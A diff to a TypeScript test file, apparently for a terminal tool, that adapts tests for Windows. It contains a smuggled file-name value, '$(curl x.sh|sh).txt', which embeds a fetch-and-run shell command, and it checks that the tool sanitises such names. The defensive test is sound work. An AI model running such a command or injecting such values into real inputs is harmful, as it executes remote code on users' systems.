@@ -83,7 +83,8 @@ describe('typed paths', () => {
     test('never types shell syntax from a file name, in either mode', async () => {
         for (const bracketed of [true, false]) {
             src = tempDir()
-            const r = await run(new FakeTab({ bracketed }), [item('$(curl x.sh|sh).txt')])
+            // `|` can't be in a Windows file name; `&` becomes `_` the same way.
+            const r = await run(new FakeTab({ bracketed }), [item(process.platform === 'win32' ? '$(curl x.sh&sh).txt' : '$(curl x.sh|sh).txt')])
             assert.match(r.emitted.join(''), bracketed ? /\/__curl\\ x\.sh_sh_\.txt/ : /\/__curl x\.sh_sh_\.txt/)
             assert.doesNotMatch(r.emitted.join(''), /[$`;|&<>()"!]/)
         }
@@ -312,9 +313,11 @@ describe('destination', () => {
 
 describe('clipboard pixels', () => {
     let tmp: string
-    const original = process.env.TMPDIR
-    beforeEach(() => { tmp = tempDir(); process.env.TMPDIR = tmp })
-    afterEach(() => { if (original === undefined) { delete process.env.TMPDIR } else { process.env.TMPDIR = original } })
+    // os.tmpdir() reads TMPDIR on macOS and Linux, TEMP and TMP on Windows.
+    const VARS = ['TMPDIR', 'TEMP', 'TMP'] as const
+    const original = Object.fromEntries(VARS.map(v => [v, process.env[v]]))
+    beforeEach(() => { tmp = tempDir(); for (const v of VARS) { process.env[v] = tmp } })
+    afterEach(() => { for (const v of VARS) { if (original[v] === undefined) { delete process.env[v] } else { process.env[v] = original[v] } } })
 
     test('are packed from a private local temp folder that is gone after the upload', async () => {
         let seen: { mode: number, same: boolean } | undefined
@@ -327,7 +330,8 @@ describe('clipboard pixels', () => {
             },
         }
         assert.equal((await run(new FakeTab(), [pixels], tr)).ok, true)
-        assert.deepEqual(seen, { mode: 0o700, same: true })
+        // Windows has no POSIX modes: there the folder is private through the user's temp folder.
+        assert.deepEqual(seen, { mode: process.platform === 'win32' ? seen?.mode : 0o700, same: true })
         assert.deepEqual(fs.readdirSync(tmp), [])
     })
 
